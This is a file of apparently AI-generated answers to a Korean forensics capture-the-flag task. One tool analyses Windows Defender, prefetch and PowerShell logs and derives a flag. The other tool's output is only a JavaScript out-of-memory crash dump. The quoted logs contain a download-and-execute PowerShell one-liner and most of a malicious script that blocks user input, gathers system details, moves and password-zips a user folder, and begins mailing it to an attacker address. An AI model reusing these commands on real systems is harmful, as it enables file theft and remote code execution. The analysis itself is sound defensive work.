@@ -1,0 +1,108 @@
+## 🧠 Ollama
+---
+관찰된 아티팩트
+
+type: eventlog_1116
+lastwritetimestamp: 2024-04-06 15:17:03
+description: TimeCreated : 2024-04-06 15:17:03.6641323 | Channel : Microsoft-Windows-Windows Defender/Operational | Provider : Microsoft-Windows-Windows Defender | EventID : 1116 | Computer : DESKTOP-JIC1U1P | Message : {"EventData":{"Data":[{"@Name":"Product Name","#text":"Microsoft Defender 바이러스 백신"},{"@Name":"Product Version","#text":"4.18.24020.7"},{"@Name":"Detection ID","#text":"{F5068A9A-5AE1-41D7-BFA3-4036F49324E6}"},{"@Name":"Detection Time","#text":"2024-04-06T15:17:02.786Z"},{"@Name":"Unused"},{"@Name":"Unused2"},{"@Name":"Threat ID","#text":"2147724348"},{"@Name":"Threat Name","#text":"TrojanDownloader:PowerShell/Ploprolo.K"},{"@Name":"Severity ID","#text":"5"},{"@Name":"Severity Name","#text":"심각"},{"@Name":"Category ID","#text":"4"},{"@Name":"Category Name","#text":"Trojan Downloader"},{"@Name":"FWLink","#text":"https://go.microsoft.com/fwlink/?linkid=37020&amp;name=TrojanDownloader:PowerShell/Ploprolo.K&amp;threatid=2147724348&amp;enterprise=0"},{"@Name":"Status Code","#text":"1"},{"@Name":"Status Description"},{"@Name":"State","#text":"1"},{"@Name":"Source ID","#text":"3"},{"@Name":"Source Name","#text":"실시간 보호 기능"},{"@Name":"Process Name","#text":"C:\\Windows\\explorer.exe"},{"@Name":"Detection User","#text":"DESKTOP-JIC1U1P\\victim"},{"@Name":"Unused3"},{"@Name":"Path","#text":"containerfile:_C:\\Users\\victim\\Downloads\\ChromeSetup - 바로 가기.lnk; file:_C:\\Users\\victim\\Downloads\\ChromeSetup - 바로 가기.lnk-&gt;[CMDEmbedded]"},{"@Name":"Origin ID","#text":"1"},{"@Name":"Origin Name","#text":"로컬 컴퓨터"},{"@Name":"Execution ID","#text":"1"},{"@Name":"Execution Name","#text":"일시 중단"},{"@Name":"Type ID","#text":"0"},{"@Name":"Type Name","#text":"구체적"},{"@Name":"Pre Execution Status","#text":"0"},{"@Name":"Action ID","#text":"9"},{"@Name":"Action Name","#text":"해당 없음"},{"@Name":"Unused4"},{"@Name":"Error Code","#text":"0x00000000"},{"@Name":"Error Description","#text":"작업을 완료했습니다. "},{"@Name":"Unused5"},{"@Name":"Post Clean Status","#text":"0"},{"@Name":"Additional Actions ID","#text":"0"},{"@Name":"Additional Actions String","#text":"No additional actions required"},{"@Name":"Remediation User"},{"@Name":"Unused6"},{"@Name":"Security intelligence Version","#text":"AV: 1.409.73.0, AS: 1.409.73.0, NIS: 1.409.73.0"},{"@Name":"Engine Version","#text":"AM: 1.1.24030.4, NIS: 1.1.24030.4"}]}}
+tag: ARTIFACT_EVENT_LOG|EVENT_ACCESSED|SEC_SUSPICIOUS_NAME|STATE_ACTIVE|TIME_CREATED|TIME_OLD
+
+type: ARTIFACT_PREFETCH
+lastwritetimestamp: 2024-04-06 15:26:44.0497678
+description: SourceFilename:POWERSHELL.EXE-CA1AE517.pf | SourceCreated:2024-04-06 15:26:54.1591024 | SourceModified:2024-04-06 15:26:54.1591024 | ExecutableName:POWERSHELL.EXE | Hash:CA1AE517 | Size:210064 | RunCount:1 | Volume0Name:\\VOLUME{01da48e83bf75931-a23c0869} | Volume0Serial:A23C0869 | Volume0Created:2024-01-17 01:55:23.6529457 | Directories:C:\\PROGRAM FILES\\...\\MICROSOFT.POWERSHELL.OPERATION.VALIDATION\\1.0.1, C:\\PROGRAM FILES\\...\\PACKAGEMANAGEMENT\\1.0.0.1, C:\\PROGRAM FILES\\...\\PESTER\\3.4.0, C:\\PROGRAM FILES\\...\\POWERSHELLGET\\1.0.0.1, C:\\PROGRAM FILES\\...\\PSREADLINE\\2.0.0, C:\\PROGRAM FILES\\...\\SYSTEM32\\KO-KR, C:\\PROGRAM FILES\\...\\V1.0\\KO-KR, C:\\PROGRAM FILES\\...\\WBEM\\KO-KR, C:\\PROGRAMDATA\\...\\PLATFORM\\4.18.24020.7-0, C:\\PROGRAMDATA\\...\\WINDOWS\\CACHES, C:\\USERS\\...\\TEMP\\ZDVSQPUJ, C:\\USERS\\...\\WINDOWS\\CACHES, C:\\USERS\\VICTIM\\DESKTOP, C:\\USERS\\VICTIM\\DOCUMENTS, C:\\USERS\\VICTIM\\DOWNLOADS, C:\\USERS\\VICTIM\\MUSIC, C:\\USERS\\VICTIM\\ONEDRIVE, C:\\USERS\\VICTIM\\PICTURES, C:\\USERS\\VICTIM\\VIDEOS, C:\\WINDOWS\\...\\CATROOT\\{F750E6C3-38EE-11D1-85E5-00C04FC295EE}, C:\\WINDOWS\\...\\GAC_64\\MSCORLIB, C:\\WINDOWS\\...\\MICROSOFT.MF49F6405#\\3B235BC53997F3E5AB62CDC3EB78AF9D, C:\\WINDOWS\\...\\MICROSOFT.P521220EA#\\FF7A1AEC0088FA023BA3A1963F8D5C94, C:\\WINDOWS\\...\\MICROSOFT.P6F792626#\\0E0301A15E88BFA9979753573BEA9D77, C:\\WINDOWS\\...\\MICROSOFT.PAE3498D9#\\B6086E57764707B440556AFA37E9C9FF, C:\\WINDOWS\\...\\MICROSOFT.PB378EC07#\\FC347E53CD5F1BBB52CB9C202F9D2944, C:\\WINDOWS\\...\\MICROSOFT.POWERSHELL.CONSOLEHOST.RESOURCES\\V4.0_3.0.0.0_KO_31BF3856AD364E35, C:\\WINDOWS\\...\\MODULES\\MICROSOFT.POWERSHELL.MANAGEMENT, C:\\WINDOWS\\...\\MODULES\\MICROSOFT.POWERSHELL.UTILITY, C:\\WINDOWS\\...\\MSCORLIB.RESOURCES\\V4.0_4.0.0.0_KO_B77A5C561934E089, C:\\WINDOWS\\...\\MSCORLIB\\316B66BA76E2CD70541B5FE8161637C9, C:\\WINDOWS\\...\\SYSTEM.CONFE64A9051#\\461761B75ED2FA689FE96EBD3F94679E, C:\\WINDOWS\\...\\SYSTEM.CONFIGURATION\\C074B95C4F5B3D7B50B918DB1D0FA56F, C:\\WINDOWS\\...\\SYSTEM.CORE\\F9C692DE2F3F66D6AEE7229F961356EF, C:\\WINDOWS\\...\\SYSTEM.DATA\\E9D781ABC86469C5CFD143724B4BFD88, C:\\WINDOWS\\...\\SYSTEM.DATA\\V4.0_4.0.0.0__B77A5C561934E089, C:\\WINDOWS\\...\\SYSTEM.DIRECTORYSERVICES\\V4.0_4.0.0.0__B03F5F7F11D50A3A, C:\\WINDOWS\\...\\SYSTEM.DIRED13B18A9#\\FDA0C98DC4734342F59CC82285ABAEE3, C:\\WINDOWS\\...\\SYSTEM.MANAA57FC8CC#\\83F2ABC4D409A28D6F0AB07C44C06343, C:\\WINDOWS\\...\\SYSTEM.MANAGEMENT.AUTOMATION.RESOURCES\\V4.0_3.0.0.0_KO_31BF3856AD364E35, C:\\WINDOWS\\...\\SYSTEM.MANAGEMENT.AUTOMATION\\V4.0_3.0.0.0__31BF3856AD364E35, C:\\WINDOWS\\...\\SYSTEM.MANAGEMENT\\B7C68CC8ACB15F91C3224B6121C8F39E, C:\\WINDOWS\\...\\SYSTEM.NUMERICS\\V4.0_4.0.0.0__B77A5C561934E089, C:\\WINDOWS\\...\\SYSTEM.TRANSACTIONS\\8E5B55063B1D67B5C37EA5053A80074E, C:\\WINDOWS\\...\\SYSTEM.TRANSACTIONS\\V4.0_4.0.0.0__B77A5C561934E089, C:\\WINDOWS\\...\\SYSTEM.XML\\2220D46DA4FCBD5F30568436FAB06654, C:\\WINDOWS\\...\\SYSTEM\\2DC3B77A1611FB9F81305B8581F98656, C:\\WINDOWS\\...\\V4.0.30319\\CONFIG, C:\\WINDOWS\\...\\V4.0.30319\\KO, C:\\WINDOWS\\APPPATCH, C:\\WINDOWS\\GLOBALIZATION\\SORTING, C:\\WINDOWS\\REGISTRATION, C:\\WINDOWS\\SYSTEM32\\DRIVERS, C:\\WINDOWS\\SYSTEM32\\KO-KR, C:\\WINDOWS\\SYSTEM32\\WBEM | FilesLoaded:C:\\ ($MFT, ANI.JPG, MERONG.EXE); C:\\PROGRAM FILES\\...\\SYSTEM32\\KO-KR\\ (CRYPT32.DLL.MUI, KERNELBASE.DLL.MUI, PROPSYS.DLL.MUI, TZRES.DLL.MUI, WINNLSRES.DLL.MUI); C:\\PROGRAM FILES\\...\\WBEM\\KO-KR\\ (WMIUTILS.DLL.MUI); C:\\PROGRAM FILES\\...\\V1.0\\KO-KR\\ (POWERSHELL.EXE.MUI); C:\\PROGRAM FILES\\...\\MICROSOFT.POWERSHELL.OPERATION.VALIDATION\\1.0.1\\ (MICROSOFT.POWERSHELL.OPERATION.VALIDATION.PSD1); C:\\PROGRAM FILES\\...\\PACKAGEMANAGEMENT\\1.0.0.1\\ (PACKAGEMANAGEMENT.PSD1); C:\\PROGRAM FILES\\...\\PESTER\\3.4.0\\ (PESTER.PSD1, PESTER.PSM1); C:\\PROGRAM FILES\\...\\POWERSHELLGET\\1.0.0.1\\ (POWERSHELLGET.PSD1, PSMODULE.PSM1); C:\\PROGRAM FILES\\...\\PSREADLINE\\2.0.0\\ (PSREADLINE.PSD1); C:\\PROGRAMDATA\\...\\PLATFORM\\4.18.24020.7-0\\ (MPCLIENT.DLL, MPOAV.DLL, MSMPLICS.DLL); 
+tag: AREA_PREFETCH,AREA_WINDOWS,ARTIFACT_PREFETCH,EVENT_EXECUTED,STATE_ACTIVE,TIME_ACCESSED,TIME_OLD
+
+type: eventlog_800
+lastwritetimestamp: 2024-04-06 15:26:49.5808586
+description: TimeCreated : 2024-04-06 15:26:49.5808586 | Channel : Windows PowerShell | Provider : PowerShell | EventID : 800 | Computer : DESKTOP-JIC1U1P | Message : {"EventData":{"Data":"$userInput = Add-Type -MemberDefinition $code -Name UserInput -Namespace UserInput -PassThru;\n, \tDetailSequence=1\n\tDetailTotal=1\n\n\tSequenceNumber=15\n\n\tUserId=DESKTOP-JIC1U1P\\victim\n\tHostName=ConsoleHost\n\tHostVersion=5.1.19041.3930\n\tHostId=a7a589b2-acc6-427b-95be-1169b23ea4a6\n\tHostApplication=powershell.exe -exec bypass -C IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/esby97/powershell_malware/master/malware.ps1');\n\tEngineVersion=5.1.19041.3930\n\tRunspaceId=95c43522-5fce-4e3b-bdc6-ab1f10033ad6\n\tPipelineId=1\n\tScriptName=\n\tCommandLine=$userInput = Add-Type -MemberDefinition $code -Name UserInput -Namespace UserInput -PassThru;\n, CommandInvocation(Add-Type): \"Add-Type\"\n매개 변수 바인딩(Add-Type): 이름=\"MemberDefinition\"; 값=\"    [DllImport(\"user32.dll\")]\n    public static extern bool BlockInput(bool fBlockIt);\"\n매개 변수 바인딩(Add-Type): 이름=\"Name\"; 값=\"UserInput\"\n매개 변수 바인딩(Add-Type): 이름=\"Namespace\"; 값=\"UserInput\"\n매개 변수 바인딩(Add-Type): 이름=\"PassThru\"; 값=\"True\"\n","Binary":""}}
+tag: ARTIFACT_EVENT_LOG|EVENT_ACCESSED|STATE_ACTIVE|TIME_CREATED|TIME_OLD
+
+type: eventlog_4104
+lastwritetimestamp: 2024-04-06 15:26:48.7206792
+description: TimeCreated : 2024-04-06 15:26:48.7206792 | Channel : Microsoft-Windows-PowerShell/Operational | Provider : Microsoft-Windows-PowerShell | EventID : 4104 | Computer : DESKTOP-JIC1U1P | Message : {"EventData":{"Data":[{"@Name":"MessageNumber","#text":"1"},{"@Name":"MessageTotal","#text":"1"},{"@Name":"ScriptBlockText","#text":"#Temporarily disable user mouse and keyboard input, $code = @\",     [DllImport(\"user32.dll\")],     public static extern bool BlockInput(bool fBlockIt);, \"@, $userInput = Add-Type -MemberDefinition $code -Name UserInput -Namespace UserInput -PassThru;, $userInput::BlockInput($true);, # collecting victime's information., # https://forsenergy.com/ko-kr/windowspowershellhelp/html/9e7b6a2d-34f7-4731-a92c-8b3382eb51bb.htm, $local_computer = Get-WmiObject -Class Win32_Desktop -ComputerName . | Select-Object -Property [a-z]*;, $bios_information = Get-WmiObject -Class Win32_BIOS -ComputerName .;, $processor = Get-WmiObject -Class Win32_Processor -ComputerName . | Select-Object -Property [a-z]*;, $computer_system = Get-WmiObject -Class Win32_ComputerSystem;, $hoxfixes = Get-WmiObject -Class Win32_QuickFixEngineering -ComputerName .;, $operating_system = Get-WmiObject -Class Win32_OperatingSystem -ComputerName . | Select-Object -Property BuildNumber,BuildType,OSType,ServicePackMajorVersion,ServicePackMinorVersion;, $local_user = Get-WmiObject -Class Win32_OperatingSystem -ComputerName . | Select-Object -Property *user*;, $logon_user = Get-WmiObject -Class Win32_ComputerSystem -Property UserName -ComputerName .;, $local_time = Get-WmiObject -Class Win32_LocalTime -ComputerName . | Select-Object -Property [a-z]*;, $victim_information = $local_computer + $bios_information + $processor + $computer_system + $hoxfixes + $operating_system + $local_user + $logon_user + $local_time;, write-host \"$victim_information\";, #Install 7zip to zip files, $workdir = \"${env:TEMP}\\randsomeware_by_hunjison\";, while (Test-Path -Path $workdir -PathType Container){ $workdir += \"a\";}, New-Item -Path $workdir -ItemType directory;, #Download the installer, $source = \"https://www.7-zip.org/a/7z1900.msi\";, $destination = \"$workdir\\7-Zip.msi\";, $WebClient = New-Object System.Net.WebClient;, $webclient.DownloadFile($source, $destination);, #Start the installation - Quite option (No UI), msiexec.exe /i \"$workdir\\7-Zip.msi\" /quiet /qn;, #Wait a few Seconds for the installation to finish, Start-Sleep -s 10;, #Remove the installer, rm -Force $workdir\\7*;, #Set source and destination of files to copy and store (ideally you would use something other than desktop), $Source = \"C:\\Users\\$env:username\\Desktop\\top_secret\";, $Destination = \"C:\\Users\\$env:username\\Desktop\\stolen_files\";, #Copy all files with certain extension and delete them in the source location, $cp = robocopy $Source $Destination /move * /e;, #Generate a random 8 character password, [Reflection.Assembly]::LoadWithPartialName(\"System.Web\");, $randomPassword = [System.Web.Security.Membership]::GeneratePassword(8,2);, #Set source for 7zip exe (usually the same path in most basic computers), $pathTo64Bit7Zip = \"C:\\Program Files\\7-Zip\\7z.exe\";, #Zip destination folder with the random password previously generated, #Hidden Process(WindowStyle);, $arguments = \"a -tzip \\\"\\\"$Destination\\\"\\\" \\\"\\\"$Destination\\\"\\\" -mx9 -p$randomPassword\";, $windowStyle = \"Hidden\";, $p = Start-Process $pathTo64Bit7Zip -ArgumentList $arguments -Wait -PassThru -WindowStyle $windowStyle;, #Delete the destination folder, $del = Remove-Item $Destination -Force -Recurse;, #Send zip folder to your e-mail, $ZipFolder = \"C:\\Users\\$env:username\\Desktop\\stolen_files.zip\";, $EmailFrom = \"HACKER@EMAIL.com\";, $EmailTo = \"hunjison@ruu.kr\";, $EmailPw = \"HACKERPASSWORD\";, $SMTPServer = \"smtp.gmail.com\", $SMTPClient = New-Object Net.Mail.SmtpCl"
+tag: ACT_EXECUTE|ARTIFACT_EVENT_LOG|EVENT_EXECUTED|STATE_ACTIVE|TIME_CREATED|TIME_OLD
+
+type: eventlog_800
+lastwritetimestamp: 2024-04-06 15:27:11.1110323
+description: TimeCreated : 2024-04-06 15:27:11.1110323 | Channel : Windows PowerShell | Provider : PowerShell | EventID : 800 | Computer : DESKTOP-JIC1U1P | Message : {"EventData":{"Data":"Add-Type -AssemblyName System.Windows.Forms;\n, \tDetailSequence=1\n\tDetailTotal=1\n\n\tSequenceNumber=19\n\n\tUserId=DESKTOP-JIC1U1P\\victim\n\tHostName=ConsoleHost\n\tHostVersion=5.1.19041.3930\n\tHostId=a7a589b2-acc6-427b-95be-1169b23ea4a6\n\tHostApplication=powershell.exe -exec bypass -C IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/esby97/powershell_malware/master/malware.ps1');\n\tEngineVersion=5.1.19041.3930\n\tRunspaceId=95c43522-5fce-4e3b-bdc6-ab1f10033ad6\n\tPipelineId=1\n\tScriptName=\n\tCommandLine=Add-Type -AssemblyName System.Windows.Forms;\n, CommandInvocation(Add-Type): \"Add-Type\"\n매개 변수 바인딩(Add-Type): 이름=\"AssemblyName\"; 값=\"System.Windows.Forms\"\n","Binary":""}}
+tag: ARTIFACT_EVENT_LOG|EVENT_ACCESSED|STATE_ACTIVE|TIME_CREATED|TIME_OLD
+
+해석 및 추론
+
+관찰된 사실:
+1. Windows Defender 이벤트 로그(EventID 1116)에서 'TrojanDownloader:PowerShell/Ploprolo.K'라는 악성코드가 탐지되었습니다. 이는 'ChromeSetup - 바로 가기.lnk' 파일을 통해 유입된 것으로 보입니다.
+
+2. PowerShell 이벤트 로그(EventID 800)에서 다음 명령어가 관찰되었습니다:
+   - `powershell.exe -exec bypass -C IEX (New-Object Net.WebClient).DownloadString('https://raw.githubusercontent.com/esby97/powershell_malware/master/malware.ps1')`
+   - 이는 원격에서 PowerShell 스크립트를 다운로드하여 실행하는 명령어입니다.
+
+3. PowerShell Operational 로그(EventID 4104)에서 악성 스크립트 내용이 확인됩니다:
+   - `$userInput::BlockInput($true);`를 통해 사용자 입력을 차단
+   - `$workdir = "${env:TEMP}\randsomeware_by_hunjison";`으로 작업 디렉토리 생성
+   - 7-Zip을 다운로드하여 설치하고 파일들을 암호화하는 랜섬웨어 행위가 포함되어 있습니다.
+
+4. Prefetch 파일(POWERSHELL.EXE-CA1AE517.pf)에서 다음 파일들이 로드된 것으로 확인됩니다:
+   - C:\ ($MFT, ANI.JPG, MERONG.EXE)
+
+5. PowerShell 이벤트 로그(EventID 800)에서 `Add-Type -AssemblyName System.Windows.Forms;` 명령어가 확인됩니다. 이는 배경화면 변경에 사용될 수 있는 Windows Forms 어셈블리를 로드하는 명령입니다.
+
+추론:
+- 악성코드는 'ChromeSetup - 바로 가기.lnk' 파일을 통해 유입된 것으로 보입니다.
+- PowerShell을 통해 원격에서 스크립트를 다운로드하여 실행했으며, 이 스크립트는 랜섬웨어 기능을 포함하고 있습니다.
+- ANI.JPG 파일이 배경화면으로 사용된 것으로 보이며, MERONG.EXE가 배경화면을 변경하는 실행 파일로 추정됩니다.
+- 악성 스크립트 실행 시간은 PowerShell Prefetch 파일 생성 시간인 2024-04-06 15:26:54로 추정됩니다.
+
+추가로 필요한 증거 / 한계:
+- 현재 증거만으로는 배경화면 변경과 직접적으로 연결되는 명확한 로그가 부족합니다.
+- 추가로 확인이 필요한 사항:
+  - 사용자 프로필의 배경화면 설정 변경 기록
+  - MERONG.EXE 파일의 상세 분석 결과
+  - Windows Event Viewer의 System 및 Application 로그
+  - 레지스트리 변경 기록 (HKCU\Control Panel\Desktop 관련 키)
+
+질문 추천:
+1. 사용자 계정의 최근 문서 및 다운로드 기록을 확인할 수 있나요?
+2. Windows Event Viewer의 System 및 Application 로그를 추가로 확인할 수 있나요?
+3. MERONG.EXE 파일의 해시값과 디지털 서명 정보를 확인할 수 있나요?
+4. 네트워크 통신 로그에서 외부 C2 서버와의 통신 흔적이 있는지 확인이 가능한가요?
+5. 레지스트리에서 배경화면 관련 설정 변경 기록을 확인할 수 있나요?
+
+종합 의견:
+- 제공된 아티팩트를 기반으로 분석한 결과, 악성코드에 감염되어 배경화면이 변경된 것으로 판단됩니다.
+- A(프로그램 이름): MERONG
+- B(이미지 파일 이름): ANI
+- C(실행 시간): 2024-04-06 15:26:54 (Unix Timestamp: 1712399214)
+
+따라서 FLAG는 DH{MERONG_ANI_1712399214} 입니다.
+
+## 🔍 Gemini
+---
+Error Code: 134
+Message: YOLO mode is enabled. All tool calls will be automatically approved.
+Loaded cached credentials.
+
+<--- Last few GCs --->
+
+[39820:000002C330151000]    89390 ms: Mark-Compact 3945.3 (4138.6) -> 3932.0 (4141.6) MB, pooled: 0 MB, 965.85 / 0.00 ms  (average mu = 0.114, current mu = 0.036) allocation failure; scavenge might not succeed
+[39820:000002C330151000]    91448 ms: Mark-Compact 3948.5 (4142.1) -> 3934.9 (4144.6) MB, pooled: 0 MB, 2016.14 / 0.00 ms  (average mu = 0.052, current mu = 0.020) allocation failure; scavenge might not succeed
+
+
+<--- JS stacktrace --->
+
+FATAL ERROR: Reached heap limit Allocation failed - JavaScript heap out of memory
+----- Native stack trace -----
+
+ 1: 00007FF617177487 node::SetCppgcReference+16583
+ 2: 00007FF6170DB1B8 v8::base::CPU::num_virtual_address_bits+103032
+ 3: 00007FF617C4C011 v8::Isolate::ReportExternalAllocationLimitReached+65
+ 4: 00007FF617C38B96 v8::Function::Experimental_IsNopFunction+3302
+ 5: 00007FF617A954E0 v8::internal::StrongRootAllocatorBase::StrongRootAllocatorBase+33904
+ 6: 00007FF617A91B6A v8::internal::StrongRootAllocatorBase::StrongRootAllocatorBase+19194
+ 7: 00007FF617AA800C v8::Isolate::GetHeapProfiler+7692
+ 8: 00007FF617AA888A v8::Isolate::GetHeapProfiler+9866
+ 9: 00007FF617AB927B v8::Isolate::GetHeapProfiler+77947
+10: 00007FF61778644B v8::base::AddressSpaceReservation::AddressSpaceReservation+323419
+11: 00007FF617D074AE v8::PropertyDescriptor::writable+726206
+12: 00007FF617D9AFA7 v8::PropertyDescriptor::writable+1331127
+13: 00007FF617CF2AA5 v8::PropertyDescriptor::writable+641717
+14: 00007FF59813D7AC
